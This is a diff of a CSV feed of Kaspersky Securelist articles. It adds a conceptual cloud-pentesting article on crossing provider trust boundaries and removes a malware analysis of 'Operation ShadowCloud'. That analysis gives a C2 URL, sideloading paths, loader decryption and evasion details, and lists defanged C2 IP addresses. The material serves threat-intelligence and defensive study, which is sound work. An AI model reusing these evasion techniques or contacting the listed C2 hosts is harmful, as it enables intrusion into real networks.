@@ -1,4 +1,295 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+56dcbfe3fc62,56dcbfe3fc62,2026-12-14 10:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Identity Security Posture Management; Cloud Risk Management; Container Security; Data Security Posture Management,Article,The cloud’s External layer: how pentesters cross the first trust boundary,https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/,"Attacker models for the cloud’s External layer External attacker without an account This model is most relevant to private corporate clouds, where self-registration isn’t available","In our previous post, we covered the basics of cloud infrastructure, dividing it into three layers: External, Overlay, and Underlay. We also explained how penetration testing exposes real risks to the whole platform, from leaks of other customers’ data and hijacked IAM service accounts to a breakout into the provider’s control plane.
+
+Now we turn to the External layer and how an ordinary customer can breach the first trust boundary: break out of their own resource and reach the service runtime, someone else’s object (such as another user’s S3 bucket), an IAM service account, or an internal infrastructure component.
+
+Disclaimer: This post is provided for informational purposes only and should not be taken as encouragement to act. Any research into a provider’s infrastructure requires their official consent and must stay within the approved testing scope.
+
+Pentesting the External layer boils down to answering a few basic questions:
+
+What data does the provider service under assessment accept from users (parameters, resource IDs, links, configurations)? For example, when a customer creates a virtual machine (VM), they provide its name and a disk snapshot ID. That tells the pentester which fields they can manipulate.
+
+Which component processes this data (the compute orchestrator, for example)? On whose behalf does it act (the provider’s service role)? And whose target object does it end up accessing: one owned by the user, another customer, or the provider (for example, someone else’s disk snapshot or a system one)?
+
+Where exactly should the system check whether the current tenant is authorized to access this object? In the example mentioned above, the snapshot ownership check should run either at the API gateway, when the request arrives, or in the orchestrator itself, before it starts deploying the disk.
+
+Once you can answer these questions precisely, the cloud service is no longer a black box. What emerges is a clear chain of components that, for example, create and maintain a managed service. User data, resource IDs, and service account tokens travel along this chain. Where these components meet is where critical access control flaws most often arise.
+
+Glossary
+
+As usual, before we dive in, here are a few complex terms used in this article.
+
+Show definitions
+
+Management ingress is customer input that changes the configuration or state of cloud resources throughout their lifecycle, from YAML manifests and JSON parameters in API requests to settings for extensions, network bindings, node types, and backups.
+
+Public data ingress is the name for the interfaces customers use to interact with a deployed, running cloud service: a PostgreSQL connection port, the S3 API, message brokers, an SQL console, a serverless function’s HTTP endpoint, or a Kubernetes Ingress controller. What users send here isn’t resource configuration but the data the product handles in normal operation.
+
+Provider-mediated processing is the scenario when a customer submits a URL, archive, backup, image, or other artifact, and the platform’s own components download, unpack, convert, scan, restore, or run it, even before the guest OS starts.
+
+Provider wrapper is the name for the components a provider builds around a base product to turn it into a managed service: authentication, billing, quotas, management agents, backup, monitoring, and internal APIs. Customers see only these components’ interface in the control panel, not the inner workings, yet those inner workings often define the real trust boundaries.
+
+Bootstrap credentials are temporary credentials a component receives at initialization to connect to the cloud control plane and obtain permanent ones.
+
+Upstream components are the original open-source components a provider builds its service on, such as OpenStack, Kubernetes, or PostgreSQL, before any provider modifications. An upstream vulnerability is a flaw in such a component’s source code, as opposed to one in the provider wrapper.
+
+Golden image is a preconfigured reference VM or container image used as a template for deploying new service instances.
+
+Worker is a background task handler that runs platform operations asynchronously: it imports images, restores backups, and converts files. A worker is a process or service, not a separate machine; a single node can run dozens of them.
+
+Node is a physical or virtual machine that runs pods and containers. Container-to-node escape is a typical way to cross an isolation boundary.
+
+Operator is a Kubernetes automation component that manages the lifecycle of applications or platform resources with no human involvement. It monitors their state and performs the required operations. A privileged operator has elevated permissions, so compromising one is especially dangerous.
+
+Metadata service (IMDS) is an internal cloud service that a VM or container can reach at a special address. It provides information about the environment and often issues temporary service account tokens. A classic target of SSRF attacks (server-side request forgery).
+
+Insecure direct object reference (IDOR) is a vulnerability where a service checks whether a user may invoke an operation but not whether the target or related object belongs to them. In the cloud, it most often shows up in operations that link several resources: attaching a volume, restoring a backup, creating an image from a disk.
+
+Managed instance is a ready-to-use PaaS (platform as a service), such as a database, message broker, or cluster node. The provider handles updates, scaling, backups, and fault tolerance, leaving the customer to configure the product and work with the data.
+
+Managed Kubernetes is a cloud service where the provider deploys and maintains the cluster’s control plane, and the customer just runs containers and applications on it. Popular examples include Amazon EKS, Google Kubernetes Engine (GKE), and Microsoft Azure AKS.
+
+Let’s also revisit a few specialized terms from the introductory post
+
+Trust boundary is a transition between zones with different levels of trust. What makes a boundary real is enforcement: authentication and authorization (IAM, RBAC), isolation (virtualization, containerization, network segmentation), cryptography (mTLS), input handling, and other controls.
+
+Tenant is a logically isolated unit within a cloud platform (think of a renter in an apartment building). A tenant can be, for example, a user (such as an organization), a separate project or account in the cloud, or another unit of administrative and resource isolation.
+
+Tenant plane comprises the IT services and data a customer manages directly: VMs, Kubernetes clusters, databases, object storage, and managed applications.
+
+Service runtime is the environment where a provider’s cloud product actually runs: a process, container, pod, VM, or microVM.
+
+Service management plane consists of the provider’s internal components that create, update, restart, back up, and delete the service runtime.
+
+IAM service account (service identity) is a dedicated digital identity that lets programs, bots, cloud services, and servers access the cloud resources they need automatically and securely, with no human involvement.
+
+Context (in cloud security) is the set of attributes and credentials that determine a subject’s current permissions and runtime environment in a system. It includes the identity in use (for example, a service account token, certificate, or key), the privilege level (roles and IAM policies), and the technical environment from which the request is initiated (container, virtual machine, or network segment).
+
+Initial zone is the context in which the researcher lands right after the first successful transition. It consists of the specific runtime, IAM service account (service identity), namespace, network routes, and the set of available services.
+
+Control plane consists of the platform components that make global management decisions and change the platform state: they allocate resources, assign permissions, configure the network, and coordinate state.
+
+Pods are the smallest compute units in Kubernetes. A pod is one or more containers deployed on the same host that share resources.
+
+Cross-tenant impact is confirmed impact from the context of one tenant on the resources of another, without a trust relationship defined by the architecture.
+
+Provider-level impact is impact on a provider’s management, infrastructure, or supply chain component that goes beyond the original tenant resource.
+
+Tenant workload is the name for any services or applications a customer runs in their tenant. It includes virtual machines, containers (such as pods in Kubernetes), serverless functions, managed databases, and any other active services that process tenant data.
+
+Attacker models for the cloud’s External layer
+
+External attacker without an account
+
+This model is most relevant to private corporate clouds, where self-registration isn’t available. Before probing customer-facing features, the attacker needs at least minimal access, whether by finding a public endpoint, bypassing registration, compromising an account, or intercepting a valid token.
+
+In public clouds, this step is usually moot: anyone can legitimately sign up, create their own project (tenant), and go straight to probing the boundaries between their resources and the provider’s infrastructure. So on these platforms, an external pentest is no less thorough just because there’s no authentication to bypass at the door. In many cases, the biggest risks to the provider come from an ordinary cloud customer. The research moves straight to the tenant administrator model (covered below), in which the attacker acts as an authorized customer.
+
+Low-privileged user inside an organization
+
+Suppose the cloud platform serves only organizations, not individuals, and the attacker has obtained credentials for an employee’s or service account from one of the customer organizations. This could be a password, API key, token, certificate, or other authentication data found in leaked dumps, a repository, or a compromised work environment.
+
+Credentials like these don’t let an attacker freely create resources such as VMs or managed services (unless the pentester gets lucky and finds privileged accounts), but they do open up much of the cloud’s public interface. That’s enough to probe IAM, role inheritance, access to existing objects, service operations, and privilege escalation paths within the tenant. Sometimes that’s all it takes to reach, say, a serverless function that makes it possible to hijack a more privileged service account.
+
+Tenant administrator
+
+This is the main model for public multi-tenant clouds. The attacker acts as a regular customer with full control over the resources in their own project, to the extent the provider allows.
+
+This access is especially handy for finding a way to break out into a provider-controlled runtime. You can create VMs and Kubernetes clusters, change managed database settings, attach service accounts, upload images, restore from backups, configure webhooks, and chain service features together.
+
+What makes the tenant administrator such a strong starting position is the ability to configure resources. The researcher doesn’t compromise a customer account or bypass IAM. We use the cloud exactly as the documentation allows and check whether an operation’s actual effect reaches beyond the promised boundaries.
+
+What’s in the attack surface
+
+Assume we already have tenant administrator privileges. That gives us almost all of the platform’s customer-facing functionality. Rather than treat every API method as its own attack category we can divide the external attack surface into three general areas.
+
+Management ingress
+
+This group covers customer input that changes the configuration or state of cloud resources at different stages of their lifecycle. Examples include YAML manifests, Terraform HCL code, JSON parameters in API requests, and key-value pairs. The user configures extensions, network bindings, service accounts, node types, backups, and dozens of other parameters through these.
+
+Here, it’s important to look beyond the ability to create, modify, or delete an object (such as a VM or any other cloud resource). The configuration parameters a customer sets determine which internal provider components get involved. One parameter launches a background import worker, another adds a privileged operator to the cluster, a third attaches a storage backend, and a fourth makes the control plane issue new credentials. By managing the state of their own resources, customers indirectly control the entire chain of services behind it.
+
+Public data ingress
+
+These are the interfaces through which a deployed service accepts user data. These could be a PostgreSQL connection port, the S3 API, a message broker, an analytics platform’s web interface, an SQL console, a container registry, a serverless function’s HTTP endpoint, a Kubernetes Ingress controller, or an API proxy for a managed service.
+
+Here, users interact not with a resource’s configuration but directly with its runtime. They send SQL queries, HTTP traffic, objects, container images, messages, files, and other data the product is meant to process in normal operation.
+
+If the product itself has a vulnerability – for example, in upstream PostgreSQL or in the provider wrapper (such as an SQL web console) – public data ingress is most often the researcher’s way into the initial zone.
+
+Provider-mediated processing
+
+This process begins where the provider’s own components process a user-supplied object. The customer submits a URL, archive, backup, image, repository, or other artifact, and the platform takes it from there: it downloads, unpacks, converts, scans, restores, or runs it.
+
+A characteristic example is the creation of a VM from a user-supplied image. The provider may accept the file through object storage, download it from an external URL, check its format, run the qemu-img utility, convert the image, write it to the backend, and only then create the VM. Before the guest OS even starts, user data has already passed through several workers in the provider’s infrastructure, each a separate attack surface.
+
+These three attack surface categories describe only the way in, not the end result of an attack. They show how user-controlled data got into the cloud. The researcher’s next job is to determine which component the data reached and which isolation boundary was successfully crossed.
+
+What we want from External layer services
+
+Being able to send the provider a YAML manifest, SQL query, or QCOW2 image isn’t an attack result in itself; it’s a standard cloud feature.
+
+The main goal in analyzing the cloud’s External layer is to get actions executed outside of the context a regular customer is supposed to control. In other words, to cross the first trust boundary.
+
+This doesn’t have to look like classic RCE, though sometimes you can execute arbitrary code in the provider’s internal environment. In most cases, analyzing the External layer results in access to a service account of a managed service, or the ability to read objects in someone else’s S3 bucket, perform operations on a tenant’s behalf, or affect a shared container registry. Escaping from a container to a shared node or from a VM to a compute host also counts as an isolation boundary violation, though technically both cross into the infrastructure layer.
+
+Then again, many cloud products allow arbitrary code execution by default. User-defined functions, cloud notebooks, CI/CD jobs, containers, and VMs are built to run untrusted code. So running the id command inside your own runtime isn’t a trust boundary violation yet.
+
+In these services, legitimate code execution (RCE) is the starting point: you go from running user code as permitted to exploring the environment, then hunting for provider credentials, and finally breaking out of the tenant.
+
+Take an ordinary VM. Having root privileges inside the guest OS isn’t a vulnerability: the customer has full control of it by design. The violation begins when that virtual machine can be used to affect the hypervisor, the host-side backend, or the hypervisor node agent.
+
+Note that uploading a malicious VM image and mounting a guest-to-host attack (breaking through the virtualization boundary to run arbitrary code on the host or hypervisor) are different vectors. If a crafted image exploits a parser or converter vulnerability before the VM starts, that’s provider-mediated processing scenario. If instead the image loads normally, the guest OS boots, and code inside it then attacks the hypervisor, that’s a move from the tenant’s VM to the provider’s physical node.
+
+Ask the same question of every finding: what context were we in before exploitation, and what new context did we gain afterward? If we remain inside our own tenant before and after the attack, the trust boundary may not have been violated at all. But if we gain access to the provider’s file system, a shared service account, someone else’s object, a shared node, or an internal API, we have grounds to speak of real damage to the cloud infrastructure.
+
+Probing external services: examples
+
+Next, we’ll look at several common services and how to reach an initial zone (a foothold for expanding the attack) through them. This isn’t an exhaustive catalog of techniques. The goal here is to show recurring mechanisms that apply across cloud products.
+
+DBaaS and SaaS
+
+DBaaS (managed databases) and SaaS platforms (software as a service) are especially good targets for exploring the External layer. They accept complex user input and process sensitive data, all while running in an environment the customer doesn’t directly control. From outside, users see only the interface itself: PostgreSQL, a BI platform, a search cluster, or an analytics service. Behind it, though, there’s usually a longer chain:
+
+A public entry point (API gateway, load balancer)
+
+A provider wrapper (authentication, billing, quotas)
+
+The product’s own process (database engine or SaaS engine)
+
+A management agent (orchestration, monitoring, updates)
+
+Backup and storage systems
+
+The provider’s internal APIs (integration with other platform services)
+
+Each hop in this chain may have its own account and isolation mechanism. So a vulnerability in an SQL function sometimes allows compromising only an isolated database process inside a container, and sometimes leads to the takeover of a service host that can reach other instances and internal services.
+
+RCE by design
+
+Running user-defined logic is often a standard feature of managed services. In DBaaS, that could mean SQL queries, stored procedures, UDFs, extensions, external tables, and import mechanisms. In SaaS, cloud notebooks, reports, templates, Git projects, workflows, and various integrations play the same role.
+
+Running user code isn’t a vulnerability in itself. The interesting part is where exactly it runs and what privileges it inherits.
+
+The provider may run this code in an isolated process, in a container next to the main database, on a shared service VM, or in a pod in a shared Kubernetes cluster. Sometimes a dedicated worker with access to backup storage and the internal network is assigned to the task, or the process inherits the service account the whole product uses.
+
+That makes legitimate code execution (RCE by design) a convenient starting point. Once we can run code, we check what file system we can access, what services we can see on the network, what local sockets are mounted, and what credentials are passed into the runtime. The result that counts here isn’t reading /etc/passwd but finding excess trust (privileges and network access) that extends beyond our own service instance.
+
+Vulnerabilities in the service itself
+
+Another way to gain an initial foothold is exploiting an ordinary vulnerability in the base product or in the provider’s custom changes. Cloud databases and SaaS platforms rarely run in a completely stock configuration. The provider changes the role model, restricts admin functions, and adds IAM integration, backup, recovery, replication, monitoring, and auto-updates. Management agents, custom modules, and internal APIs appear alongside the product.
+
+All these modifications are meant to make the service manageable and secure, but they also create new trust boundaries. The flaw may lie not in PostgreSQL itself but in how the provider redefined roles, issued a certificate, or connected the managed database instance to the internal network.
+
+ExtraReplica, a vulnerability in Azure Database for PostgreSQL Flexible Server, is a good example. First, the researchers exploited a flaw in PostgreSQL’s provider-modified role model, which let them run OS commands inside their own managed instance. That alone gave them a new runtime, but the main damage came to light later.
+
+The instance could reach the internal network where other customers’ databases resided. It then turned out that the check of the client certificate’s Common Name wasn’t strictly tied to a specific instance. That let the researchers authenticate as the replication user on a different tenant’s database (owned by their second account) and confirm that cross-tenant data could be read.
+
+This case matters for more than the PostgreSQL exploit. It shows how an attack typically progresses:
+
+Executing code inside the attacker’s own managed instance
+
+Breaking out into the shared internal network
+
+Abusing excess access privileges
+
+Compromising another tenant
+
+A similar approach featured in the BrokenSesame case, where researchers analyzed Alibaba’s cloud PostgreSQL services. Their attack chain let them escape from a database container to its Kubernetes node, see other customers’ objects, and obtain credentials for a private container registry.
+
+These credentials were meant only for pulling images, but a misconfiguration gave them write access. So a local compromise of one runtime could potentially turn into a supply chain attack: overwriting a shared image could affect every newly created database instance. The same principles apply to SaaS, only the user input looks different. Users don’t submit SQL functions, but they can manage Git dependencies, connections to data sources, templates, and background jobs.
+
+A Tenable Research study uncovered two new vulnerabilities in Google Looker, an enterprise business intelligence platform, that allowed an attacker to fully compromise a service instance. Manipulating a LookML project’s configuration and external dependencies led to an attack chain that involved modifying Git hooks and executing code on the platform server. The other vulnerability let an attacker spoof a database connection name and redirect a user project to Looker’s own internal MySQL database. For Google-managed installations, the researchers also described a potential path to cross-tenant data through compromised shared secrets.
+
+This case clearly shows why you can’t assess SaaS like an ordinary web app. Users may not be able to run commands on the instance directly, but the service still lets them control backend operations: importing dependencies, accessing Git, generating reports, connecting to databases, and launching background jobs. Any such feature can turn out to be a hidden interface to a provider-side runtime.
+
+Changing management ingress to expose vulnerabilities
+
+Vulnerabilities may be exploited directly through SQL queries or the SaaS runtime, but the right conditions are often set up earlier, when the resource is configured.
+
+When creating a managed database, the customer chooses the engine version, extensions, network mode, replication, backup and restore options, service account, encryption keys, and logging settings. In SaaS, the user may connect a Git repository, set up a webhook, create a database connection, import a project, or install a plug-in.
+
+In these scenarios, management ingress doesn’t contain the vulnerability itself but makes an attack chain possible:
+
+The customer changes the resource configuration.
+
+The provider kicks off the corresponding internal operation.
+
+Previously unavailable functionality appears in the system.
+
+The researcher can now exploit a vulnerability in the product itself or in the provider wrapper.
+
+For example, enabling an extension adds new SQL functions and operators; restoring from backup starts a separate background process. Enabling high availability mode for a database activates replication components and issues internal certificates. And integrating object storage introduces service credentials the runtime didn’t have before.
+
+So you can’t treat resource settings as a passive set of parameters. Sometimes flipping a single flag effectively creates a new component with its own network, account, and trust model.
+
+Managed Kubernetes
+
+From the outside, managed Kubernetes looks like an ordinary cluster, but it’s really two systems. The first is Kubernetes itself, which the customer manages. The second is the provider wrapper, which creates the control plane, adds worker nodes, issues certificates, upgrades versions, and connects the cluster to other cloud services.
+
+This leads to an important distinction. Getting cluster superuser (cluster-admin) privileges in your own cluster usually doesn’t violate a trust boundary. Many managed offerings grant customers these privileges by default.
+
+The researcher’s goal is to break out of the customer’s Kubernetes context into a provider-managed component. This could be a worker node, a management cluster, a privileged operator, a cluster provisioning service, a shared registry, or a service account that serves multiple environments.
+
+The provider’s own wrapper
+
+The public API of a managed Kubernetes service almost never acts as a simple proxy to kube-apiserver. Between them sits the provider’s own control plane, and a request passes through the following chain of components (one possible implementation of the control plane in managed Kubernetes):
+
+A public API
+
+The provider’s REST/gRPC service
+
+An operation queue
+
+An operator or a compute node
+
+The Kubernetes API and cloud API
+
+The specific protocol used to talk to the cluster control plane isn’t that important. What matters is what travels along this chain with the request: tenant, cluster and node group IDs, network settings, service accounts, and bootstrap credentials.
+
+Asynchronous operations deserve special attention. Cluster creation, node group addition, version upgrades, certificate rotation, and kubeconfig retrieval usually run as separate background jobs. Each has its own identifiers, status endpoints, logs, and results.
+
+Just because authorization is checked when a job starts doesn’t mean it’s checked again when the result is read. Sometimes, if the primary resource is properly protected, but the operation object itself isn’t, someone else’s kubeconfig or temporary credentials can leak through the orchestrator’s auxiliary endpoint rather than the cluster’s own API.
+
+Components inside the cluster
+
+A managed cluster almost always contains provider-specific components. The cloud controller manager creates load balancers, CSI attaches disks, the autoscaler manages VMs, the monitoring agent ships telemetry, and the backup operator talks to external storage. These components get elevated privileges to do their jobs. Their identity may be trusted not only by the customer cluster’s Kubernetes API but also by external cloud APIs.
+
+So once you control a pod or node, look beyond the standard Kubernetes service accounts. The provider-installed agents are far more interesting: what tokens are mounted in them, what sockets they can reach, and what resources they can manage.
+
+Allowlists add attack surface. A provider may bar regular customers from running privileged pods while allowing its own system pods to be privileged. Such a scheme is only as secure as the way it decides whether a pod belongs to the trusted category.
+
+Research into GKE Autopilot found exactly this problem. The platform used OPA Gatekeeper and its own authorization system to restrict customer workloads. However, researchers managed to bypass the check for allowlisted pods. As a result, a customer workload gained access to host components, broke out to the node, and then escalated privileges using system pods’ privileged service accounts.
+
+The Azurescape case demonstrated this logic even more clearly. Azure Container Instances (ACI) hosted customer containers in shared (multi-tenant) Kubernetes clusters. First, the researchers escaped from the container to the physical node. They then obtained the token of a service bridge component and used it to access the Kubernetes API. In the end, they could run commands in other customers’ containers.
+
+Strictly speaking, ACI is a containers-as-a-service (CaaS) offering, not managed Kubernetes. Architecturally, though, this chain neatly illustrates the risk of platforms built on shared Kubernetes: compromising one customer container, escaping to the node, and hijacking the provider’s service account leads to control over other customers’ resources.
+
+How management ingress changes a cluster’s internal architecture
+
+A managed Kubernetes configuration defines not only cluster settings but also which provider components run inside the cluster. Enabling autoscaling adds a service that can create and delete VMs. Attaching Persistent Volumes activates CSI and the storage API. A load balancer brings in a network operator. Monitoring adds a privileged metrics collector. Backup adds a compute node with access to object storage.
+
+Escaping a pod isn’t the only attack surface, so examining managed Kubernetes only from inside a pod isn’t enough. It’s just as worthwhile to try combinations of cluster creation parameters and see which new backends are activated, which accounts appear, and how they’re linked to tenant objects. Flaws often arise not in Kubernetes itself but where the cluster, network, node group, service account, and internal operator meet.
+
+OpenStack public interfaces: the external attack surface
+
+In an OpenStack-based cloud, customers can work either through the provider’s custom control panel or directly through the core components’ APIs. Keystone handles identity, Nova works with VMs, Neutron enables networking, Cinder facilitates block storage, Glance is the image service, and Swift is the object storage system. The provider can layer its own API, additional IAM, and a separate web console on top.
+
+As a result, the same operation is often available through several paths:
+
+Through the web console, which calls the provider’s API, which in turn calls the OpenStack API
+
+Directly through the OpenStack API using the OpenStack CLI
+
+With Terraform, which can use either the provider’s API or directly the OpenStack API
+
+These multiple routes give the researcher room to maneuver. Just because an operation isn’t available in the web console (there’s simply no button for it, for example) doesn’t mean you can’t perform it through Nova or Cinder. The reverse is also true: the provider’s own API may filter requests and check permissions more strictly than native OpenStack components do.
+
+Core component vulnerabilities and misconfigurations
+
+OpenStack comprises many services, so some attack chains against the External layer start with known vulnerabilities in the source code of core components or in the libraries they use (so-called upstream vulnerabilities).
+
+In OSSA-2024-001, a specially crafted QCOW2 image could reference a local file on the server. When processing such an image, Cinder, Glance, or Nova returned the contents of the referenced file to an authenticated user. This is a classic trust boundary crossing: the customer creates or imports an image through the public API, and the provider-side QCOW2 handler then parses the untrusted file and reads local data from the server. So this case spans two attack surfaces at once: management ingress and provider-mediated process [truncated for CSV - full text is in the JSON export]"
 c123597112e4,c123597112e4,2026-12-11 10:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Attack Path Prediction; Identity Security Posture Management; Server & Workload Protection,Article,How we use ML tools to detect lateral movement,https://securelist.com/ml-algorithm-for-detecting-lateral-movement/122219/,"We added various combinations of features, but not all of them improved detection accuracy","Introduction
 
 Lateral movement is a MITRE ATT&CK tactic (TA0008) where attackers move between compromised systems within the same network. At this stage, the attackers already have a valid compromised account, which they use to access other, potentially more interesting hosts in the victim’s infrastructure. To stay hidden, attackers may rely on legitimate tools for lateral movement, such as RDP, SMB, WinRM, or WMI. Administrators, service accounts, and regular users all use these same tools, so telling a malicious logon apart from a legitimate one is a difficult detection problem.
@@ -3394,458 +3685,3 @@ buildersemp[.]sharepoint[.]com cskautogo[.]sharepoint[.]com
 Proxy C2 server
 
 104[.]194[.]154[.]28 216[.]73[.]158[.]72 122[.]147[.]252[.]16 103[.]106[.]230[.]33 123[.]58[.]205[.]105 223[.]165[.]4[.]203 172[.]86[.]66[.]19 103[.]214[.]68[.]20 216[.]146[.]25[.]173 103[.]137[.]63[.]39 103[.]227[.]224[.]189 104[.]194[.]152[.]173 66[.]42[.]52[.]137 153[.]75[.]94[.]148 45[.]59[.]124[.]164 104[.]194[.]153[.]161 153[.]75[.]95[.]27 216[.]73[.]158[.]117 154[.]205[.]154[.]209 43[.]134[.]62[.]111 38[.]54[.]17[.]113 38[.]52[.]17[.]113"
-d4081605b8b8,d4081605b8b8,2026-11-17 08:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Endpoint Security; Threat Intelligence; File Security,Article,Operation ShadowCloud: cloud service–based backdoors targeting government networks in Asia and Africa. Part 1,https://securelist.com/operation-shadowcloud-gitdoor/122004/,"Pattern disassembly If the pattern is found, the code first installs a vectored exception handler and clears the hardware breakpoint by zeroing the CONTEXT","Introduction
-
-In early 2026, we identified a new, active intrusion campaign that we have named Operation ShadowCloud. The threat actor behind it is abusing the legitimate MeshAgent utility to drop two brand-new backdoors. These implants hide their command‑and‑control (C2) traffic behind cloud services Microsoft SharePoint, GitHub, and Ably, allowing the implants to blend in with normal traffic, effectively evading network-based detections.
-
-We’ve called the implants GraphDoor and GitDoor, reflecting the cloud platform they use for C2. While their C2 protocols differ, the two backdoors share key capabilities:
-
-On‑demand plug-in download: fetching additional modules as needed
-
-In‑memory shellcode injection: loading malicious code directly into memory to extend functionality without touching the disk
-
-The threat actor specifically deploys a modified Erfrp client and Ably messaging service-based plug-ins to proxy traffic between infected systems and C2 servers.
-
-In addition to the plug-ins, we uncovered several shellcode families, most of them delivered as COFF (Common Object File Format) binaries. Our analysis reveals a sophisticated, modular toolset actively maintained and updated with multiple observed backdoor versions in the wild. We found victims in Asia and Africa, primarily within the government sector.
-
-In a recent brief, Sophos touched on a fragment of this campaign. In this two‑part blog, we dive deeper, detailing the backdoors’ C2 communication methods, the assortment of shellcode families and plug-ins that the threat actor delivers to the compromised machines, and the infrastructure we observed supporting the operation. We also highlight the attribution clues:
-
-This article (Part 1 of the story) deals with the initial infection vector, the GitDoor backdoor, and various shellcode families the threat actor drops onto target machines.
-
-Part 2 provides details on the GraphDoor backdoor and the plug-in suite (Keylogging, Process Listing, Screen Capturing, Modified Erfrp Proxy, and Ably Channel Proxy) and examines the evidence that points to links with Chinese‑speaking threat groups.
-
-Initial infection
-
-During our investigation, we uncovered two separate instances of the MeshCentral Agent (MD5: 74b025084026d8d9a64661bf995d835b), which were launched inside a Taiwanese organization. MeshCentral is a web‑based tool that provides remote‑desktop control, command‑line access, and file‑management capabilities.
-
-The exact entry point that let the attackers install the agent is unknown, but evidence points to the reuse of a prior infection already present on the network.
-
-The MeshCentral Agent was hard‑coded to reach a remote server at wss://27.102.66[.]162:443/agent.ashx. Once the C2 session was established, the adversary used the agent to drop three additional items on the endpoint:
-
-A legitimate binary used for DLL sideloading
-
-A malicious loader DLL responsible for unpacking and executing further code
-
-An encrypted file containing the core payload
-
-1st Instance C:\windows\system32\start.exe: legitimate Sandboxie Start binary C:\windows\system32\sbiedll.dll: malicious loader C:\windows\system32\config.ini: encrypted backdoor file 2nd Instance C:\Windows\system32\dts\pc\apo4x\dtsapo4service.exe: legitimate Python application binary C:\Windows\System32\dts\pc\apo4x\python39.dll: malicious loader C:\Windows\system32\dts\pc\apo4x\config.ini: encrypted backdoor file
-
-The threat actor used trusted executables to side-load malicious loader DLLs. We identified the following loaders used in these attacks: jli.dll, SbieDll.dll, python39.dll, WINMM.dll, and libcef.dll, which were dropped onto the host and then implicitly loaded by the respective legitimate binaries: the OpenJDK platform binary (javaw.exe, MD5: 8b78ef5609d942036e93721d75bd1f29), Sandboxie Start (start.exe, MD5: be739a7036dc8e2ee8608fba13c8c3a4), a Python application (pythonw.exe, MD5: 84802caf2579cfe7a38f079a64a3cd22), and the Sysinternals Screen Magnifier tool (zoomit.exe, MD5: d955d03104f988582cbd2967177693d3), which the attackers started as a Windows service.
-
-Loaders
-
-We discovered two distinct loaders, each using a different method to decode the encrypted backdoor payload. In both cases, the loader first decrypts the payload and then injects the resulting code into the current process’s memory. Loader (Type 1) employs a hybrid scheme: first running the data through an RC4 stream cipher and then applying an XOR mask, while Loader (Type 2) simplifies the process by using a straight XOR operation alone.
-
-Type 1 Loader (MD5 32151547d912488ac5242731057170a3)
-
-The loader jli.dll reads the file config.ini (MD5: 3896d44bc6d517291c60ee3f70543a31) located next to it using the native NtCreateFile/NtReadFile calls, then it transforms the obtained data through the following steps to generate the final backdoor:
-
-Base64‑decodes the data with a custom character set (ABCDEFGHIJ01234ZYXWVUTSRQPONMLKzyxwvutsrqponmlkjihgfedcba98765/+)
-
-Decrypts the first layer of encryption with a 16-byte RC4 key that varies across samples
-
-Decrypts the second layer of encryption with a 16‑byte XOR key, which is also sample‑specific
-
-Transforms the decrypted backdoor bytes by abusing the RtlEthernetAddressToStringA and RtlEthernetStringToAddressA APIs to evade defenses. First, RtlEthernetAddressToStringA is used to convert the decrypted backdoor bytes into an Ethernet MAC‑address string.
-
-Convert bytes to MAC address string
-
-Then RtlEthernetStringToAddressA is used to translate a human‑readable MAC address string into a six‑byte binary format, and the resulting bytes are written to memory newly allocated via an AllocADsMem API call.
-
-Convert MAC address string to bytes
-
-Finally, the loader changes the memory protection to PAGE_EXECUTE_READWRITE using VirtualProtect and jumps to the MZ header, which acts as a trampoline into bootstrap code. Since the decrypted backdoor executable is already in memory‑mapped format, the bootstrap code simply performs relocation, resolves imports, and, depending on whether the payload is an executable or a DLL, invokes its entry point. The bootstrap code dynamically resolves API addresses and uses CRC32 to compute a hash of each API name. Both the import library name and the associated API name are XOR‑decrypted with a hardcoded 7‑byte key \x11\xAF\xCE\xDC\xA6\x12\x05 before resolution.
-
-Execution from MZ bytes
-
-Another similar loader jli.dll (MD5: e9d4081fac4a5111e6856f333d490439) has a different approach to API resolution. It reads an encrypted blob from config.ini (MD5: b930fb3ab14fe45b378d5acfa6e0a763), which decrypts to bootstrap code together with a backdoor executable (GraphDoor MD5: 14ec33ea808e697870d00c5e434c2952), which can be either an EXE or a DLL. The bootstrap code resolves the required APIs using an FNV‑1 hash. In the API hashing function, the FNV_offset_basis value changes, but the FNV_prime constant always remains 0x1000193. Once the necessary functions are resolved, the bootstrap code creates a file-mapping object called Local\sm%lu (where %lu is the current PID). Next, it reflectively loads the backdoor into its own process space and jumps to the backdoor’s entry point. If the payload is a DLL and exports functions, each export name is hashed with FNV‑1 and compared against the hard‑coded value 0x974C9EB; a match triggers that export. For cleanup, the bootstrap invokes the DLL’s DllMain with DLL_PROCESS_DETACH, unloads any loaded libraries via FreeLibrary, and releases the allocated memory with VirtualFree.
-
-Type 2 Loader (MD5 e63ec733393e4e7e3424cbff918003a3)
-
-This loader is internally named SbieDll_st.dll. Before attempting to prepare and execute the backdoors, it performs a few checks on the infected machine. It first searches for the byte pattern \x48\x83\xC4\x68\xC3, which disassembles into the instructions shown below, inside KERNEL32.DLL and KernelBase.dll.
-
-Pattern disassembly
-
-If the pattern is found, the code first installs a vectored exception handler and clears the hardware breakpoint by zeroing the CONTEXT.DR7 register. It then verifies that the current process’s name matches a hard‑coded value. After passing these checks, it reads an encrypted blob from config.ini (MD5: 6a54f8008ee659b6923abf5dba2b2cc1) located in the module’s directory. Then it transforms the obtained data through the following steps:
-
-Base64‑decoding the data
-
-XOR‑decrypting it with a hardcoded 16‑byte key that changes per sample
-
-The resulting data is a backdoor executable (GitDoor MD5: 552f0a9cc5fc3755721fa49be05e8035). The loader allocates memory in the current process, copies the decrypted backdoor code into that region, and starts a new thread at the MZ header, which acts as a trampoline into a bootstrap routine identical to that of the Type 1 loader. Before allocating memory and executing the backdoor code, the loader checks the OS version; on Windows 8 (6.2) or newer, it uses the native APIs NtAllocateVirtualMemory, RtlMoveMemory, and NtCreateThreadEx for memory allocation and code execution, while on older systems it falls back to the standard APIs VirtualAlloc, RtlMoveMemory, and CreateThread.
-
-Backdoors
-
